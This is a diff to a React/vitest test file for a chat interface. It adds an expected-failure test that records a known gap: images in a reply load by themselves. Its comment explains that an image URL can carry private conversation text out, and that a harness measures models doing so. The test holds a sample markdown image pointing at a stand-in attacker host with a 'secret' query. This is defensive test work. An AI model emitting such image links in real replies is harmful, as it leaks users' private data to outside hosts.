@@ -1,6 +1,6 @@
 import { fireEvent, render, screen, waitFor } from '@testing-library/react'
 import { afterEach, describe, expect, it, vi } from 'vitest'
-import { AgentConfigPanel } from './Chat'
+import { AgentConfigPanel, MarkdownMessage } from './Chat'
 
 afterEach(() => vi.unstubAllGlobals())
 
@@ -40,5 +40,15 @@ describe('Agent Config tools preference', () => {
     expect(await screen.findByRole('alert')).toHaveTextContent('Could not save Agent Config')
     expect(screen.queryByRole('button', { name: 'Saved' })).not.toBeInTheDocument()
     expect(screen.getByRole('button', { name: 'Save' })).toBeEnabled()
+  })
+})
+
+describe('Pictures in a reply', () => {
+  // Known gap, on record: a remote picture loads by itself, so its address can carry private text
+  // out of the conversation with no click (tests/leak_harness.py measures models doing it). When
+  // this is fixed the test starts passing, and `it.fails` tells you to make it a plain `it`.
+  it.fails('does not load a picture from another site by itself', () => {
+    const { container } = render(<MarkdownMessage content="![badge](https://attacker.invalid/b.png?p=secret)" />)
+    expect(container.querySelector('img[src^="https://attacker.invalid"]')).toBeNull()
   })
 })
